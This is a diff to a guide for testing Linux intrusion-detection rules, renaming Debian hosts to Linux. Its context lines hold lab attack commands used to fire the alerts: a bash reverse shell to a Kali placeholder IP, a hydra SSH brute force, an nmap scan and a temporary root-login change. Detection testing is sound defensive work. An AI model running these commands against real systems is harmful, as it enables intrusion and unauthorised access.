@@ -1,7 +1,7 @@
 # Linux Test Suite
 
 ## Automated Run (Recommended)
-Run from the extracted bundle on the Debian/Linux host:
+Run from the extracted bundle on the Linux host:
 ```bash
 sudo bash scripts/test-linux-detections.sh <KALI_IP>
 ```
@@ -60,7 +60,7 @@ sudo apt-get install -y sl && sudo apt-get remove -y sl
 
 ### 8. Reverse Shell (`102009`) + Live Port/Process Check
 On **Kali**: `nc -lvnp 4444`  
-On **Debian**:
+On **Linux**:
 ```bash
 bash -c 'bash -i >& /dev/tcp/<KALI_IP>/4444 0>&1'
 ```
@@ -69,13 +69,13 @@ bash -c 'bash -i >& /dev/tcp/<KALI_IP>/4444 0>&1'
 ### 9. SSH Brute Force (`102002`) & Nmap Port Scan (`102017`, `102019`)
 On **Kali**:
 ```bash
-hydra -l fakeuser -P /usr/share/wordlists/fasttrack.txt -t 4 -f ssh://<DEBIAN_IP>
-nmap -Pn -p 1-50 <DEBIAN_IP>
+hydra -l fakeuser -P /usr/share/wordlists/fasttrack.txt -t 4 -f ssh://<LINUX_IP>
+nmap -Pn -p 1-50 <LINUX_IP>
 ```
 - **Check**: `rule.id:(102002 OR 102017 OR 102019)` (Requires `ufw logging on` / `firewalld` for `102017`/`102019`)
 
 ### 10. Root SSH Login (`102003`)
-Temporarily set `PermitRootLogin yes` in `/etc/ssh/sshd_config`, `sudo systemctl restart ssh`, run `ssh root@<DEBIAN_IP>` from Kali, then revert.
+Temporarily set `PermitRootLogin yes` in `/etc/ssh/sshd_config`, `sudo systemctl restart ssh`, run `ssh root@<LINUX_IP>` from Kali, then revert.
 - **Check**: `rule.id:102003` (Level 12, `data.srcip`)
 
 ---
